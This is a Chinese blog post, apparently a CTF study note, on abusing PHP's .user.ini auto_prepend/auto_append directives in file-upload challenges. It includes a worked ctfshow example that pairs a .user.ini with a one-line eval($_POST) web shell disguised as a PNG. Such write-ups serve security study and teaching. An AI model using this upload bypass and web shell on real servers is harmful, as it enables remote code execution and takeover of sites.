@@ -1,0 +1,49 @@
+{
+  "title": ".user.ini文件上传知识点",
+  "date": "2025-05-27T21:09:28+08:00",
+  "lastmod": "2025-05-27T21:10:38+08:00",
+  "draft": false,
+  "url": "/2025/05/27/user-ini文件上传知识点/",
+  "wordpress_id": 490,
+  "wordpress_source": "https://sun1028.top/2025/05/27/user-ini%e6%96%87%e4%bb%b6%e4%b8%8a%e4%bc%a0%e7%9f%a5%e8%af%86%e7%82%b9/",
+  "description": "说在前面 最近有实验室的小朋友做文件上传的题目，对这个点没有理太清楚 所以我来详细整理一下，顺便当做自己复习了 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">说在前面</h1>
+<p class="wp-block-paragraph">最近有实验室的小朋友做文件上传的题目，对这个点没有理太清楚</p>
+<p class="wp-block-paragraph">所以我来详细整理一下，顺便当做自己复习了</p>
+<h1 class="wp-block-heading">.user.ini文件</h1>
+<p class="wp-block-paragraph">先来看看官方手册的解释</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250527150917558-1024x380.png"><img alt="" class="wp-image-499" data-original="/wp-content/uploads/2025/05/image-20250527150917558-1024x380.png" decoding="async" height="380" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/05/image-20250527150917558-1024x380.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph"><code>.user.ini</code> 是 PHP 为 <strong>非 CGI 模式（主要是 FastCGI）</strong> 提供的一种<strong>目录级配置文件机制</strong>，用于设置当前目录及其子目录的 PHP 配置项</p>
+<p class="wp-block-paragraph"><code>.user.ini</code> 允许你在项目目录中<strong>局部修改 PHP 配置</strong></p>
+<p class="wp-block-paragraph">可以看到是说对每个目录的ini文件配置，也就是常说的，对所在目录的ini配置</p>
+<p class="wp-block-paragraph">仅可以被fastcgi sapi/cgi进行处理，其中大部分网站都会用fastcgi，可以理解它是提供web服务器一种api，同时apache/nginx/iis这些服务器会依靠这种api来运行的</p>
+<p class="wp-block-paragraph">官方文档中可以看到并不是对任何php配置都能使用<code>.user.ini</code>进行更改的</p>
+<p class="wp-block-paragraph">由于php处于安全性和对权限管理的考虑，分出了四种INI模式（INI 模式是 PHP 为每一个配置项定义的“修改权限范围”）</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>模式名</th><th>意思</th><th>能修改位置</th></tr></thead><tbody><tr><td><code>INI_SYSTEM</code></td><td><strong>系统级配置</strong>，安全敏感，<strong>只能在 php.ini</strong></td><td><code>php.ini</code>, <code>httpd.conf</code></td></tr><tr><td><code>INI_PERDIR</code></td><td><strong>目录级配置</strong>，可在 <code>.htaccess</code> / <code>.user.ini</code></td><td>适合 Apache / Nginx 配置</td></tr><tr><td><code>INI_USER</code></td><td><strong>用户级配置</strong>，可在 <code>ini_set()</code> 脚本内设置</td><td>脚本内部、<code>.user.ini</code>、注册表</td></tr><tr><td><code>INI_ALL</code></td><td><strong>全范围可设置</strong>，可在任何地方</td><td>最灵活，几乎无限制</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">从列表可以看出<code>.user.ini</code>除了<code>INI_SYSTEM</code>模式下的配置项不可改外，其他的三种都可以</p>
+<p class="wp-block-paragraph"><a href="https://www.php.net/manual/zh/ini.list.php">php.ini配置选项列表</a></p>
+<p class="wp-block-paragraph">从这看就一目了然了</p>
+<p class="wp-block-paragraph">其中对于文件上传，我们常用到的更改就是这两个</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250527153049817.png"><img alt="" class="wp-image-498" data-original="/wp-content/uploads/2025/05/image-20250527153049817.png" decoding="async" height="436" loading="lazy" sizes="auto, (max-width: 865px) 100vw, 865px" src="/wp-content/uploads/2025/05/image-20250527153049817.png" width="865"/></div></figure>
+<p class="wp-block-paragraph">即会包含和运行文件</p>
+<pre class="wp-block-preformatted">//.user.ini<br/>​<br/>auto_prepend_file=shell.php<br/>auto_append_file=shell.php</pre>
+<p class="wp-block-paragraph">总结一下关于此类型的文件上传类型流程</p>
+<p class="wp-block-paragraph">一般首先是上传<code>.user.ini</code>文件，其中通过修改那两个配置项来使得我们后续要上传的文件可以被包含和执行</p>
+<p class="wp-block-paragraph">但是注意仅仅是对当前目录下修改的配置可用</p>
+<h1 class="wp-block-heading">例题</h1>
+<p class="wp-block-paragraph">简单拿ctfshow的第153题为例子吧</p>
+<p class="wp-block-paragraph">就是考最简单的<code>.user.ini</code></p>
+<p class="wp-block-paragraph">就是单纯准备的这俩</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250527210329427-1.png"><img alt="" class="wp-image-496" data-original="/wp-content/uploads/2025/05/image-20250527210329427-1.png" decoding="async" height="233" loading="lazy" src="/wp-content/uploads/2025/05/image-20250527210329427-1.png" width="102"/></div></figure>
+<pre class="wp-block-preformatted">//.user.ini<br/>auto_append_file=1.png<br/>​<br/>//1,png<br/>&lt;?php eval($_POST[1]);?&gt;</pre>
+<p class="wp-block-paragraph">注意是在<code>/upload</code>路径下生效的，所以我们转到此路径</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250527210656189-2.png"><img alt="" class="wp-image-497" data-original="/wp-content/uploads/2025/05/image-20250527210656189-2.png" decoding="async" height="167" loading="lazy" sizes="auto, (max-width: 880px) 100vw, 880px" src="/wp-content/uploads/2025/05/image-20250527210656189-2.png" width="880"/></div></figure>
+<p class="wp-block-paragraph">flag在源码里</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250527210710069-1.png"><img alt="" class="wp-image-493" data-original="/wp-content/uploads/2025/05/image-20250527210710069-1.png" decoding="async" height="273" loading="lazy" sizes="auto, (max-width: 478px) 100vw, 478px" src="/wp-content/uploads/2025/05/image-20250527210710069-1.png" width="478"/></div></figure>
+
